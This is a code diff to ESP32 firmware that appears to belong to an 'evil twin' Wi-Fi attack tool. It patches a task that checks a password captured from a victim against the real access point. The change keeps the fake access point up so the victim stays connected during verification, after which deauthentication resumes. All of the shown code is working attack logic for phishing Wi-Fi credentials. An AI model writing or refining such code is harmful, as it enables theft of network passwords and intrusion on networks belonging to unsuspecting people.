@@ -4194,17 +4194,9 @@ static void et_verify_task(void *arg) {
     esp_wifi_disconnect();
     vTaskDelay(pdMS_TO_TICKS(400));
 
-    /* AP interface temporarily band karo taake STA freely scan kar sake.
-     * ESP-IDF: AP active ho to STA usi channel par scan karta hai. */
-    wifi_config_t ap_saved;
-    bool ap_was_on = false;
-    if (s_et_active) {
-        if (esp_wifi_get_config(WIFI_IF_AP, &ap_saved) == ESP_OK) ap_was_on = true;
-        wifi_config_t ap_empty;
-        memset(&ap_empty, 0, sizeof(ap_empty));
-        esp_wifi_set_config(WIFI_IF_AP, &ap_empty);
-    }
-
+    /* AP band MAT karo: victim connected rahega.
+     * ESP32 single radio: AP active ho to STA usi channel par scan karta hai.
+     * Is liye STA ko AP ke channel (s_et_channel) par hi verify karo. */
     int attempt = 0;
     while (attempt < 2 && s_et_verify_state == 1 && s_et_active) {
         wifi_config_t cfg;
@@ -4213,10 +4205,10 @@ static void et_verify_task(void *arg) {
         memcpy(cfg.sta.ssid, s_et_ssid, (size_t)slen);
         int plen = (int)strlen(s_et_verify_pass); if (plen > 64) plen = 64;
         memcpy(cfg.sta.password, s_et_verify_pass, (size_t)plen);
-        cfg.sta.channel = 0;   /* all-channel scan */
+        cfg.sta.channel = s_et_channel;   /* AP ke channel par hi scan */
         cfg.sta.bssid_set = 1;
         memcpy(cfg.sta.bssid, s_et_bssid, 6);
-        cfg.sta.scan_method = WIFI_ALL_CHANNEL_SCAN;
+        cfg.sta.scan_method = WIFI_FAST_SCAN;
         cfg.sta.sort_method = WIFI_CONNECT_AP_BY_SIGNAL;
         cfg.sta.threshold.authmode = WIFI_AUTH_OPEN;
         cfg.sta.pmf_cfg.capable = true;
@@ -4227,7 +4219,7 @@ static void et_verify_task(void *arg) {
         vTaskDelay(pdMS_TO_TICKS(200));
         esp_wifi_connect();
         int waited = 0;
-        while (s_et_verify_state == 1 && waited < 12000 && s_et_active) {
+        while (s_et_verify_state == 1 && waited < 10000 && s_et_active) {
             if (s_sta_connected) break;
             if (s_et_discon_events > 0) {
                 int r = s_et_last_reason;
@@ -4259,7 +4251,7 @@ static void et_verify_task(void *arg) {
             esp_wifi_disconnect();
             vTaskDelay(pdMS_TO_TICKS(500));
         } else {
-            if (waited >= 12000) {
+            if (waited >= 10000) {
                 s_et_verify_state = 4;
                 snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Timeout (reason %d)", r);
             } else {
@@ -4269,12 +4261,6 @@ static void et_verify_task(void *arg) {
         }
     }
     if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(300)); }
-
-    /* AP wapas chalu karo (verify ke baad) */
-    if (ap_was_on && s_et_active) {
-        esp_wifi_set_config(WIFI_IF_AP, &ap_saved);
-        vTaskDelay(pdMS_TO_TICKS(200));
-    }
 
     if (s_et_active) {
         s_et_deauth_stop = false;
